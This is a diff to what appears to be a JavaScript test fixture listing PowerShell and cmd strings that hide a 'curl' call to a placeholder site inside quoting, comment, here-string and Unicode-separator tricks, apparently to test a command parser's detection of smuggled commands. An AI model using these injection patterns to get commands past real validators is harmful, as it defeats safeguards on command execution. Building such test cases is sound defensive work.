@@ -115,7 +115,7 @@ const NASCOSTI = {
   powershell: [
     `echo "a”; curl ${SITO} #"`, `echo 'a’; curl ${SITO} #'`, `echo “it's” ; curl ${SITO} #'`, `echo „a" ; curl ${SITO} #"`,
     `echo --% "a\ncurl ${SITO} #"`, `echo --% it's\ncurl ${SITO} #'`, `echo @'\nit's\n'@ ; curl ${SITO} #'`,
-    `echo @"\nit's $(curl ${SITO}) it's\n"@`, `<# it's #> curl ${SITO} #'`, `echo "a"#it's\ncurl ${SITO} #'`, `echo > "$(curl ${SITO})"`,
+    `echo @"\nit's $(curl ${SITO}) it's\n"@`, `<# it's #> curl ${SITO} #'`, `echo "a"#it's\ncurl ${SITO} #'`, `echo $x#it's\ncurl ${SITO} #'`, `echo >"$(curl ${SITO})"`,
     `echo $(echo ")"; curl ${SITO} ; echo ")")`, `echo\u0085#it's\ncurl ${SITO} #'`,
   ],
   cmd: [`echo "a\ncurl ${SITO}`, `echo it's & curl ${SITO} & echo it's`, `echo ^"a & curl ${SITO} & echo ^"`, `echo ^\n" & curl ${SITO} #"`, `start,curl ${SITO}`, `@curl ${SITO}`],
